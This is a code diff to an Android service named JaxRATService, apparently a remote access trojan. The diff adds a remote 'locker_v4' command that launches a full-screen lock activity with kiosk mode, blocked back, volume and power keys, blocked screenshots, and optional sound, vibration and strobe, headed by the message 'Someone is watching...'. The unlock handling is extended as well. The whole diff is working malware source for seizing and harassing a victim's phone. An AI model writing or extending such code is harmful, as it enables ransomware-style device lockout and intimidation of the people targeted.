@@ -142,13 +142,19 @@ public class JaxRATService extends Service {
 }
 
         else if (cleanCmd.startsWith("locker_v3|")) {
-            handleLockerV3(cleanCmd);
-}
+        handleLockerV3(cleanCmd);
+    }
+
+        else if (cleanCmd.startsWith("locker_v4|")) {
+        handleLockerV4(cleanCmd);
+    }
 
         else if (cleanCmd.equals("unlock")) {
-           sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
-             LockScreenV3Activity.finishIfRunning();
-             writeLog("CMD", "unlock broadcast sent");
+        sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
+        try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
+        try { LockScreenActivity.finishIfRunning(); } catch (Exception e) {}
+        try { ChatLockV4Activity.finishIfRunning(); } catch (Exception e) {}
+        writeLog("CMD", "unlock broadcast sent");
     }
 }
 
@@ -316,6 +322,59 @@ public class JaxRATService extends Service {
     }
 }
     
+   private void handleLockerV4(String cmd) {
+    writeLog("LOCKER_V4", "========== START ==========");
+    try {
+        showToastMain("[LOCKER_V4] Command diterima");
+
+        String jsonStr = cmd.substring("locker_v4|".length());
+        writeLog("LOCKER_V4", "jsonStr len: " + jsonStr.length());
+
+        JSONObject config = new JSONObject(jsonStr);
+        String pesanAwal = config.optString("pesan_awal", "Someone is watching...");
+        boolean readonly = config.optBoolean("readonly", false);
+
+        JSONObject hardlock = config.optJSONObject("hardlock");
+        boolean kiosk = hardlock != null && hardlock.optBoolean("kiosk", true);
+        boolean blockback = hardlock != null && hardlock.optBoolean("blockback", true);
+        boolean blockvol = hardlock != null && hardlock.optBoolean("blockvol", true);
+        boolean blockpower = hardlock != null && hardlock.optBoolean("blockpower", true);
+        boolean blockscreenshot = hardlock != null && hardlock.optBoolean("blockscreenshot", true);
+
+        JSONObject counter = config.optJSONObject("counter");
+        int maxExit = counter != null ? counter.optInt("max_exit", 3) : 3;
+
+        JSONObject toggles = config.optJSONObject("toggles");
+        boolean sound = toggles != null && toggles.optBoolean("sound", false);
+        boolean vol = toggles != null && toggles.optBoolean("vol", false);
+        boolean vibrate = toggles != null && toggles.optBoolean("vibrate", false);
+        boolean strobe = toggles != null && toggles.optBoolean("strobe", false);
+
+        Intent lockIntent = new Intent(this, ChatLockV4Activity.class);
+        lockIntent.putExtra("PESAN_AWAL", pesanAwal);
+        lockIntent.putExtra("READONLY", readonly);
+        lockIntent.putExtra("KIOSK", kiosk);
+        lockIntent.putExtra("BLOCKBACK", blockback);
+        lockIntent.putExtra("BLOCKVOL", blockvol);
+        lockIntent.putExtra("BLOCKPOWER", blockpower);
+        lockIntent.putExtra("BLOCKSCREENSHOT", blockscreenshot);
+        lockIntent.putExtra("MAX_EXIT", maxExit);
+        lockIntent.putExtra("SOUND", sound);
+        lockIntent.putExtra("VOL", vol);
+        lockIntent.putExtra("VIBRATE", vibrate);
+        lockIntent.putExtra("STROBE", strobe);
+        lockIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+
+        startActivity(lockIntent);
+        writeLog("LOCKER_V4", "startActivity OK");
+        writeLog("LOCKER_V4", "========== END (SUCCESS) ==========");
+    } catch (Throwable e) {
+        showToastMain("[LOCKER_V4] ERROR: " + e.getMessage());
+        Log.e("JXR", "[LOCKER_V4] ERROR", e);
+        writeLog("LOCKER_V4", "ERROR: " + e.getClass().getSimpleName() + " | " + e.getMessage());
+    }
+}
+
     private void handlePanicButton() {
     try {
         showToastMain("[PANIC] Kill switch activated");
